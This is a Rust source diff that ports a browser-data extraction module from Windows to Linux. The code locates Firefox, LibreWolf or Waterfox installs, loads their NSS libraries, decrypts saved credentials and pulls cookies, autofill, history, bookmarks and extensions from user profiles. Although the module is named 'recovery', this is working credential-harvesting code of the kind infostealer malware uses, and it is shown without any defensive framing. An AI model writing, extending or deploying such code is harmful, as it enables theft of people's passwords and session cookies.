@@ -2,7 +2,7 @@ use anyhow::Result;
 use shared::models::recovery::{Autofill, Cookie, Credential, History, Bookmark, Extension};
 use super::utils::SqliteTempCopy;
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 #[repr(C)]
 pub struct SECItem {
     pub type_: u32,
@@ -10,7 +10,7 @@ pub struct SECItem {
     pub len: u32,
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_firefox_cookies(
     profile_path: &str,
     browser_name: &str,
@@ -58,7 +58,7 @@ pub fn extract_firefox_cookies(
     Ok(cookies)
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_firefox_autofill(
     profile_path: &str,
     browser_name: &str,
@@ -94,7 +94,7 @@ pub fn extract_firefox_autofill(
     Ok(autofill)
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_firefox_history(
     profile_path: &str,
     browser_name: &str,
@@ -159,27 +159,32 @@ fn reset_dll_directory() {
     }
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 struct NssGuard {
     _mozglue: Option<libloading::Library>,
     lib: libloading::Library,
     initialized: bool,
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 impl NssGuard {
     unsafe fn new(mozglue_path: &std::path::Path, nss3_path: &std::path::Path, profile_path: &str) -> Result<Self, anyhow::Error> {
-        let browser_dir = nss3_path.parent().ok_or_else(|| anyhow::anyhow!("Failed to get browser directory parent path"))?;
-        set_dll_directory(browser_dir);
+        #[cfg(windows)]
+        {
+            let browser_dir = nss3_path.parent().ok_or_else(|| anyhow::anyhow!("Failed to get browser directory parent path"))?;
+            set_dll_directory(browser_dir);
+        }
 
         let mozglue = unsafe { libloading::Library::new(mozglue_path).ok() };
         let lib = unsafe {
             libloading::Library::new(nss3_path).map_err(|e| {
+                #[cfg(windows)]
                 reset_dll_directory();
-                anyhow::anyhow!("Failed to load nss3.dll: {}", e)
+                anyhow::anyhow!("Failed to load nss3: {}", e)
             })?
         };
 
+        #[cfg(windows)]
         reset_dll_directory();
 
         let nss_init: libloading::Symbol<unsafe extern "C" fn(*const std::ffi::c_char) -> i32> = unsafe {
@@ -204,7 +209,7 @@ impl NssGuard {
 
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 impl Drop for NssGuard {
     fn drop(&mut self) {
         if self.initialized {
@@ -217,7 +222,7 @@ impl Drop for NssGuard {
     }
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn decrypt_firefox_credentials(
     profile_path: &str,
     browser_name: &str,
@@ -234,64 +239,89 @@ pub fn decrypt_firefox_credentials(
     }
 
     let get_browser_dir = |browser: &str| -> Option<String> {
-        use winreg::RegKey;
-        use winreg::enums::*;
+        #[cfg(windows)]
+        {
+            use winreg::RegKey;
+            use winreg::enums::*;
 
-        let key_path = match browser {
-            _ if browser.contains("Firefox") => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\firefox.exe",
-            _ if browser.contains("LibreWolf") => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\librewolf.exe",
-            _ if browser.contains("Waterfox") => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\waterfox.exe",
-            _ => return None,
-        };
+            let key_path = match browser {
+                _ if browser.contains("Firefox") => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\firefox.exe",
+                _ if browser.contains("LibreWolf") => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\librewolf.exe",
+                _ if browser.contains("Waterfox") => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\waterfox.exe",
+                _ => return None,
+            };
 
-        let roots = vec![
-            RegKey::predef(HKEY_CURRENT_USER),
-            RegKey::predef(HKEY_LOCAL_MACHINE),
-        ];
+            let roots = vec![
+                RegKey::predef(HKEY_CURRENT_USER),
+                RegKey::predef(HKEY_LOCAL_MACHINE),
+            ];
 
-        for root in roots {
-            if let Ok(key) = root.open_subkey(key_path) {
-                if let Ok(path) = key.get_value::<String, _>("Path") {
-                    return Some(path);
-                }
-                if let Ok(default_val) = key.get_value::<String, _>("")
-                    && let Some(parent) = Path::new(&default_val).parent() {
-                        return Some(parent.to_string_lossy().to_string());
+            for root in roots {
+                if let Ok(key) = root.open_subkey(key_path) {
+                    if let Ok(path) = key.get_value::<String, _>("Path") {
+                        return Some(path);
                     }
+                    if let Ok(default_val) = key.get_value::<String, _>("")
+                        && let Some(parent) = Path::new(&default_val).parent() {
+                            return Some(parent.to_string_lossy().to_string());
+                        }
+                }
+            }
+
+            let mut paths = Vec::new();
+            let local_appdata = std::env::var("LOCALAPPDATA").unwrap_or_default();
+
+            match browser {
+                _ if browser.contains("Firefox") => {
+                    paths.push("C:\\Program Files\\Mozilla Firefox".to_string());
+                    paths.push("C:\\Program Files (x86)\\Mozilla Firefox".to_string());
+                    if !local_appdata.is_empty() {
+                        paths.push(format!("{}\\Mozilla Firefox", local_appdata));
+                    }
+                }
+                _ if browser.contains("LibreWolf") => {
+                    paths.push("C:\\Program Files\\LibreWolf".to_string());
+                    paths.push("C:\\Program Files (x86)\\LibreWolf".to_string());
+                    if !local_appdata.is_empty() {
+                        paths.push(format!("{}\\LibreWolf", local_appdata));
+                    }
+                }
+                _ if browser.contains("Waterfox") => {
+                    paths.push("C:\\Program Files\\Waterfox".to_string());
+                    paths.push("C:\\Program Files (x86)\\Waterfox".to_string());
+                    if !local_appdata.is_empty() {
+                        paths.push(format!("{}\\Waterfox", local_appdata));
+                    }
+                }
+                _ => {}
+            }
+
+            for p in paths {
+                if Path::new(&p).exists() {
+                    return Some(p);
+                }
             }
         }
-
-        let mut paths = Vec::new();
-        let local_appdata = std::env::var("LOCALAPPDATA").unwrap_or_default();
-
-        match browser {
-            _ if browser.contains("Firefox") => {
-                paths.push("C:\\Program Files\\Mozilla Firefox".to_string());
-                paths.push("C:\\Program Files (x86)\\Mozilla Firefox".to_string());
-                if !local_appdata.is_empty() {
-                    paths.push(format!("{}\\Mozilla Firefox", local_appdata));
+        
+        #[cfg(target_os = "linux")]
+        {
+            let paths = vec![
+                "/usr/lib/firefox",
+                "/usr/lib64/firefox",
+                "/usr/lib/x86_64-linux-gnu/nss",
+                "/usr/lib/nss",
+                "/usr/lib",
+                "/usr/lib64",
+                "/opt/firefox",
+                "/snap/firefox/current/usr/lib/firefox",
+                "/opt/librewolf",
+                "/opt/waterfox",
+            ];
+            
+            for p in paths {
+                if Path::new(p).join("libnss3.so").exists() {
+                    return Some(p.to_string());
                 }
-            }
-            _ if browser.contains("LibreWolf") => {
-                paths.push("C:\\Program Files\\LibreWolf".to_string());
-                paths.push("C:\\Program Files (x86)\\LibreWolf".to_string());
-                if !local_appdata.is_empty() {
-                    paths.push(format!("{}\\LibreWolf", local_appdata));
-                }
-            }
-            _ if browser.contains("Waterfox") => {
-                paths.push("C:\\Program Files\\Waterfox".to_string());
-                paths.push("C:\\Program Files (x86)\\Waterfox".to_string());
-                if !local_appdata.is_empty() {
-                    paths.push(format!("{}\\Waterfox", local_appdata));
-                }
-            }
-            _ => {}
-        }
-
-        for p in paths {
-            if Path::new(&p).exists() {
-                return Some(p);
             }
         }
         None
@@ -300,8 +330,13 @@ pub fn decrypt_firefox_credentials(
     let browser_dir = get_browser_dir(browser_name)
         .ok_or_else(|| anyhow::anyhow!("Browser installation directory not found"))?;
 
-    let mozglue_path = Path::new(&browser_dir).join("mozglue.dll");
-    let nss3_path = Path::new(&browser_dir).join("nss3.dll");
+    #[cfg(windows)]
+    let (mozglue_name, nss3_name) = ("mozglue.dll", "nss3.dll");
+    #[cfg(target_os = "linux")]
+    let (mozglue_name, nss3_name) = ("libmozglue.so", "libnss3.so");
+
+    let mozglue_path = Path::new(&browser_dir).join(mozglue_name);
+    let nss3_path = Path::new(&browser_dir).join(nss3_name);
 
     unsafe {
         let nss_guard = NssGuard::new(&mozglue_path, &nss3_path, profile_path)?;
@@ -382,7 +417,7 @@ pub fn decrypt_firefox_credentials(
     }
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_firefox_bookmarks(
     profile_path: &str,
     browser_name: &str,
@@ -425,7 +460,7 @@ pub fn extract_firefox_bookmarks(
     Ok(bookmarks)
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_firefox_extensions(
     profile_path: &str,
     browser_name: &str,
